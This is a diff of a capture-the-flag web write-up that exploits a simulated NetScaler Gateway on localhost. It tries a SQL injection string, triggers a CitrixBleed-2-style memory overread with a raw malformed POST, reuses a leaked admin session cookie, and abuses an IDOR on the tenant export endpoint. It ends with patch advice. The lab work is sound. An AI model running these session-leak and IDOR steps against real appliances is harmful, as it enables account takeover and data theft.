@@ -1,10 +1,13 @@
-# Gateway Writeup
+# Gateway Writeup | ReCTF 2026
 
-*web: medium*
+Category: Web
+Difficulty: Medium
 
-## 1. Initial Recon
+Gateway is a NetScaler Gateway login page, the VPN appliance kind. the server header says `NSGW14.1 Python/3.12.16` and the footer says build 43.56. if that version number means nothing to you yet, it will in a second.
 
-a NetScaler Gateway login page. server header says NSGW14.1 Python/3.12.16 and the footer says build 43.56. the right card gives the admin surface away:
+## First look
+
+it's a login page, but the card on the right spills the admin surface for free,
 
 ```
 Admin console: /admin/tenants, /admin/export?tenant=N
@@ -13,13 +16,22 @@ Tenants: 3 configured
 
 ![gateway login](screenshots/01-login.png)
 
-touching `/admin/tenants` or `/admin/export` without a session just 302s to `/`.
+touching `/admin/tenants` or `/admin/export` without a session just 302s back to `/`. so i need a session, and specifically an admin one.
 
-the hint says freshly patched to 14.1-43.56 but it still answers a malformed login with more than it should. that's the CitrixBleed-2 family (CVE-2025-5777): a malformed login makes the appliance over-read memory and prepend it to the response.
+the hint says it was freshly patched to 14.1-43.56 but still "answers a malformed login with more than it should". i'll be honest, my first instinct was sql injection. i tried `' OR '1'='1'--` in the username with an empty password and actually got a cookie back,
 
-## 2. Normal Login
+```
+Initialized=1
+NSC_AAA=dc75e2ce2077d21c8f27c5f278b5755c; path=/
+```
 
-a normal post just initializes a session:
+so naturally i stuffed that into my cookies and hit `/admin/tenants`. nope, straight back to `/`. that NSC_AAA is just a low-priv gateway session, it doesnt mean anything to the admin console. dead end, but it taught me what a normal session cookie looks like.
+
+back to that hint. "freshly patched to 14.1-43.56" plus "answers a malformed login with more than it should" is pointing dead at CitrixBleed-2 (CVE-2025-5777), the family where a malformed login makes the appliance over-read memory and prepend it to the response.
+
+## A normal login first
+
+a normal post just initializes a session, nothing interesting,
 
 ```
 $ curl -s -i -X POST http://localhost:8110/p/u/doAuthentication.do -d 'login=guest&passwd=guest'
@@ -30,11 +42,11 @@ Initialized=1
 NSC_AAA=34a8b95bf23d2d929d24e38d62822f38; path=/
 ```
 
-that cookie is an unprivileged user, `/admin/tenants` still redirects to `/`.
+thats `Initialized=1` and a fresh guest cookie. normal. now break it.
 
-## 3. Malformed Login = Memory Overread
+## The malformed login
 
-the trick is to send a body with no `=` at all. a raw POST with body `login` (Content-Length 5):
+the trick is sending a body with no `=` in it at all. the parser expects `key=value` pairs, so a lone token walks it off the end of the buffer, and it formats whatever is sitting in adjacent memory into the response. a raw POST with the body `login` (Content-Length 5),
 
 ```
 $ printf 'POST /p/u/doAuthentication.do HTTP/1.1\r\nHost: localhost:8110\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 5\r\nConnection: close\r\n\r\nlogin' | nc localhost 8110
@@ -46,31 +58,31 @@ Initialized=0
 ; GET / HTTP/1.1; Accept: text/html; POST /p/u/doAuthentication.do; NSC_AAA=36aaafb7c030a9f1b9f549bea1d72e40; POST /p/u/doAuthentication.do; NSC_AAA=36aaafb7c030a9f1b9f549bea1d72e40; ...
 ```
 
-instead of `Initialized=1` we get `Initialized=0` followed by ~200 bytes of appliance memory: a pool of recent AAA request records that rotates on every request. each record looks like:
+instead of `Initialized=1` we get `Initialized=0` and then ~200 bytes of appliance memory, a little pool of recent AAA request records that rotates every request. each record looks like,
 
 ```
 NSC_AAA=<32 hex>; user=<name>; <METHOD> <path>;
 ```
 
-the parser expects key=value pairs and walks off the end of the buffer when a token has no `=`, then formats adjacent memory into the response.
+voila, memory overread. the cookies are just lying there in the response.
 
 ![malformed login leak](screenshots/02-malformed-leak.png)
 
-## 4. Leaking an Admin Session
+## Fishing out the admin session
 
-sent the malformed login a few times and scraped the `NSC_AAA` values out of the response. most records are my own `user=guest` logins. but one record has no `user=` field at all:
+so i sent the malformed login a bunch of times and scraped every `NSC_AAA` out of the responses. most of them are my own `user=guest` records, which are useless. but one record stood out because it has no `user=` field at all,
 
 ```
 POST /p/u/doAuthentication.do; NSC_AAA=36aaafb7c030a9f1b9f549bea1d72e40;
 ```
 
-that's an internal/admin session token (it's seeded into the pool, the leak is the only place it shows up since there's no `user=` field for it). the token is random per instance. dropped it into the cookie:
+small side story, i genuinely went back and forth on this one. the record right next to it said `user=guest`, so at first i assumed this cookie was also just a guest session (my deepseek chat was very confident it was a guest cookie too and kept telling me to look for `NSC_USER`/`NSC_TASS`). but the thing is, that `user=guest` was just adjacent memory, it belonged to a different record. this token has no user field because its the internal/admin session, it only ever shows up here in the leak. so i just tried it,
 
 ```
 $ curl -s -H 'Cookie: NSC_AAA=36aaafb7c030a9f1b9f549bea1d72e40' http://localhost:8110/admin/tenants
 ```
 
-now we're in the admin console, session scope tenant 1 (ops-internal). tenants:
+and we're in the admin console, scoped to tenant 1 (ops-internal),
 
 ```
 1  ops-internal                 gold        /admin/export?tenant=1
@@ -80,9 +92,11 @@ now we're in the admin console, session scope tenant 1 (ops-internal). tenants:
 
 ![admin tenants](screenshots/03-admin-tenants.png)
 
-## 5. Tenant Scope Bypass
+turns out the leaked cookie was the admin one all along. trust the leak, not the memory next to it.
 
-the session is scoped to tenant 1 but the export endpoint doesn't check that. tenant 3 is the restricted one:
+## Tenant scope bypass
+
+the session is scoped to tenant 1, but tenant 3 is the restricted `acquisition-due-diligence` one, and that's clearly where the goods are. so does the export endpoint actually check my scope? lets find out,
 
 ```
 $ curl -s -H 'Cookie: NSC_AAA=36aaafb7c030a9f1b9f549bea1d72e40' 'http://localhost:8110/admin/export?tenant=3'
@@ -92,8 +106,14 @@ $ curl -s -H 'Cookie: NSC_AAA=36aaafb7c030a9f1b9f549bea1d72e40' 'http://localhos
 
 ![tenant 3 export](screenshots/04-export-flag.png)
 
-two bugs chained: the memory overread leaks a privileged session token, then the export endpoint lets that session read any tenant.
+nope, no scope check at all. plain IDOR on the `tenant` parameter.
 
 ```
 rectf26{0v3rr34d_t0_s3ss10n_t0_1d0r}
 ```
+
+and again the flag spells out the chain, overread to session to idor. two bugs stacked, the memory overread hands you a privileged token, and the export endpoint lets that token read any tenant it wants.
+
+## Patching
+
+two separate fixes, one per bug. first, the overread, zero/initialize that login buffer properly so a malformed body cant make the parser read past it (the actual CVE fix). second, the IDOR, the export endpoint has to check that your session is actually allowed to touch the tenant you asked for, not just that you have a valid admin cookie. fixing only one of these still leaves you owned, so do both.
